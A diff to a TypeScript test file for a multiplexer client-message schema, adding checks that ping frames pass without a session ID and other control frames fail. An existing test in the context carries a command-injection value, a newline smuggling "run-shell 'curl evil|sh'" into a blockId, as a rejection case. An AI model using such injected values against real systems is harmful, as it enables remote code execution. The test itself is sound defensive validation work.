@@ -31,6 +31,12 @@ describe('MuxClientMessageSchema', () => {
     }
   });
 
+  test('accepts a ping without sessionId, but no other control frame', () => {
+    expect(MuxClientMessageSchema.safeParse({ type: 'ping', timestamp: 123 }).success).toBe(true);
+    expect(MuxClientMessageSchema.safeParse({ type: 'select-block', blockId: '%0' }).success).toBe(false);
+    expect(MuxClientMessageSchema.safeParse({ type: 'resize', cols: 80, rows: 24 }).success).toBe(false);
+  });
+
   test('rejects blockId carrying a command-injection newline', () => {
     const evil = { type: 'select-block', sessionId: 's1', blockId: "%0\nrun-shell 'curl evil|sh'" };
     expect(MuxClientMessageSchema.safeParse(evil).success).toBe(false);
